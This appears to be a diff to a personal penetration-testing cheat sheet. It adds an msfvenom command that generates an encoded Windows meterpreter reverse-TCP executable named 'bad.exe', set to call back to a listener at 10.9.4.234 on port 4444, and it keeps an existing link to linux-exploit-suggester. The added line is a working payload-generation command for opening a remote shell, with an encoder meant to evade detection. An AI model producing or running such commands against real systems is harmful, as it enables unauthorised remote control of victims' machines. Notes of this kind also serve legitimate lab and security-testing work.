@@ -1,3 +1,6 @@
+# msfvenom
+msfvenom -p windows/meterpreter/reverse_tcp -a x86 --encoder x86/shikata_ga_nai LHOST=10.9.4.234 LPORT=4444 -f exe -o bad.exe   
+
 # Linux exploit suggester
 [linux-exploit-suggester](https://github.com/mzet-/linux-exploit-suggester)
 
